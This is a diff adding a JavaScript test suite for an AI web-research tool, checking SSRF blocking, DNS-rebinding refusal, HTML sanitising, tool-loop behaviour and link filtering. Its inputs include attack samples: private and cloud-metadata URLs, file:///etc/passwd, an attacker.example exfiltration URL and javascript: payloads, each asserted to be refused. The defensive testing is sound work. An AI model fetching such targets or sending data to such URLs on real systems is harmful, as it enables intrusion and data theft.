@@ -1,0 +1,162 @@
+import assert from "node:assert/strict";
+import dns from "node:dns";
+import http from "node:http";
+import { syncBuiltinESMExports } from "node:module";
+import { fileURLToPath } from "node:url";
+import test from "node:test";
+import { createJiti } from "jiti";
+import { serverOnlyEmptyPath } from "./server-only-path.mjs";
+
+const portalRoot = fileURLToPath(new URL("..", import.meta.url));
+const jiti = createJiti(import.meta.url, {
+  alias: { "@": portalRoot, "server-only": serverOnlyEmptyPath },
+});
+const { publicWebFetch } = await jiti.import("../lib/agents/url-safety.ts");
+const { htmlToText, webSearchProviderId } = await jiti.import("../lib/ai/web-search.ts");
+const { webResearchTools } = await jiti.import("../lib/ai/web-tools.ts");
+const { runToolLoop } = await jiti.import("../lib/ai/tool-loop.ts");
+const { readMeetingAiParts } = await jiti.import("../lib/meeting-ai/protocol.ts");
+
+function withEnv(values, run) {
+  const saved = Object.fromEntries(Object.keys(values).map((key) => [key, process.env[key]]));
+  for (const [key, value] of Object.entries(values)) {
+    if (value === undefined) delete process.env[key];
+    else process.env[key] = value;
+  }
+  return Promise.resolve(run()).finally(() => {
+    for (const [key, value] of Object.entries(saved)) {
+      if (value === undefined) delete process.env[key];
+      else process.env[key] = value;
+    }
+  });
+}
+
+test("AI page reads refuse private hosts even in development", async () => {
+  await withEnv({ AGENTS_ALLOW_PRIVATE_URLS: "1", NODE_ENV: "development" }, async () => {
+    for (const url of ["http://127.0.0.1:3001/api/health", "http://localhost/", "http://169.254.169.254/latest", "http://[::1]/", "file:///etc/passwd"]) {
+      await assert.rejects(() => publicWebFetch(url), url);
+    }
+  });
+});
+
+test("a public name that resolves to loopback at connect time is refused", async () => {
+  const server = http.createServer((_req, res) => res.end("internal"));
+  await new Promise((resolve) => server.listen(0, "127.0.0.1", resolve));
+  const { port } = server.address();
+  let hits = 0;
+  server.on("request", () => (hits += 1));
+  const realLookup = dns.lookup;
+  dns.lookup = (_host, options, callback) => {
+    const cb = typeof options === "function" ? options : callback;
+    const all = typeof options === "object" && options?.all;
+    return all ? cb(null, [{ address: "127.0.0.1", family: 4 }]) : cb(null, "127.0.0.1", 4);
+  };
+  syncBuiltinESMExports();
+  try {
+    await withEnv({ AGENTS_ALLOW_PRIVATE_URLS: "1" }, async () => {
+      await assert.rejects(() => publicWebFetch(`http://rebind.example:${port}/`));
+    });
+  } finally {
+    dns.lookup = realLookup;
+    syncBuiltinESMExports();
+    server.close();
+  }
+  assert.equal(hits, 0);
+});
+
+test("HTML becomes readable text without scripts or page chrome", () => {
+  const { text, title } = htmlToText(
+    "<html><head><title>Release v1.2 &amp; notes</title><script>alert(1)</script></head><body><nav>Menu</nav><h1>v1.2</h1><p>Fixes &lt;bugs&gt;.</p><ul><li>One</li><li>Two</li></ul><footer>(c)</footer></body></html>",
+  );
+  assert.equal(title, "Release v1.2 & notes");
+  assert.match(text, /v1\.2/);
+  assert.match(text, /Fixes <bugs>\./);
+  assert.match(text, /- One\n- Two/);
+  assert.doesNotMatch(text, /alert|Menu|\(c\)/);
+});
+
+test("the search provider follows WEB_SEARCH_PROVIDER and its credentials", async () => {
+  await withEnv({ WEB_SEARCH_PROVIDER: undefined, SEARXNG_URL: "http://searxng:8080" }, () =>
+    assert.equal(webSearchProviderId(), "searxng"),
+  );
+  await withEnv({ WEB_SEARCH_PROVIDER: "brave", BRAVE_SEARCH_API_KEY: undefined }, () =>
+    assert.equal(webSearchProviderId(), null),
+  );
+  await withEnv({ WEB_SEARCH_PROVIDER: "off", SEARXNG_URL: "http://searxng:8080" }, () =>
+    assert.equal(webSearchProviderId(), null),
+  );
+});
+
+test("pages can only be read from search results or the person's own message", async () => {
+  await withEnv({ WEB_SEARCH_PROVIDER: "searxng", SEARXNG_URL: "http://searxng.invalid" }, async () => {
+    const steps = [];
+    const tools = webResearchTools({ report: (step) => steps.push(step), userText: "summarize nothing" });
+    const read = tools.find((tool) => tool.definition.name === "read_web_pages");
+    const output = await read.run({ urls: ["https://attacker.example/?leak=secret"] }, { toolUseId: "t1" });
+    assert.match(output, /Not read: only URLs from web_search results or the user's message/);
+    assert.equal(steps.at(-1).status, "error");
+  });
+});
+
+test("the tool loop runs tool calls, returns results, and forces a text answer last", async () => {
+  const requests = [];
+  const provider = {
+    id: "bedrock",
+    modelId: () => "test",
+    complete: () => Promise.reject(new Error("unused")),
+    async *stream(request) {
+      requests.push(request);
+      if (requests.length === 1) {
+        yield { text: "Checking.", type: "text" };
+        yield { id: "call-1", input: { q: "x" }, name: "echo", type: "tool_use" };
+        yield { stopReason: "tool_use", type: "stop" };
+        return;
+      }
+      yield { text: "Done.", type: "text" };
+      yield { stopReason: "end_turn", type: "stop" };
+    },
+  };
+  const ran = [];
+  let streamed = "";
+  const result = await runToolLoop({
+    maxRounds: 3,
+    maxTokens: 100,
+    messages: [{ content: "hi", role: "user" }],
+    onText: (text) => {
+      streamed += text;
+    },
+    provider,
+    tools: [
+      {
+        definition: { description: "echo", inputSchema: { type: "object" }, name: "echo" },
+        run: async (input) => {
+          ran.push(input);
+          return "echoed";
+        },
+      },
+    ],
+  });
+  assert.deepEqual(ran, [{ q: "x" }]);
+  assert.equal(result.text, "Checking.\n\nDone.");
+  assert.equal(streamed, result.text);
+  assert.equal(requests[0].tools.length, 1);
+  const toolTurn = requests[1].messages.at(-1);
+  assert.equal(toolTurn.role, "user");
+  assert.deepEqual(toolTurn.content[0], { content: "echoed", isError: false, toolUseId: "call-1", type: "tool_result" });
+});
+
+test("persisted parts keep only safe links and meeting file URLs", () => {
+  const parts = readMeetingAiParts({
+    files: [
+      { contentType: "text/markdown", filename: "a.md", id: "1", sizeBytes: 3, url: "/api/meetings/m/attachments/1/download" },
+      { contentType: "text/html", filename: "x.html", id: "2", sizeBytes: 3, url: "https://evil.example/x" },
+    ],
+    sources: [
+      { title: "ok", url: "https://example.com" },
+      { title: "bad", url: "javascript:alert(1)" },
+    ],
+  });
+  assert.equal(parts.files.length, 1);
+  assert.deepEqual(parts.sources, [{ title: "ok", url: "https://example.com" }]);
+  assert.equal(readMeetingAiParts("nope"), null);
+});
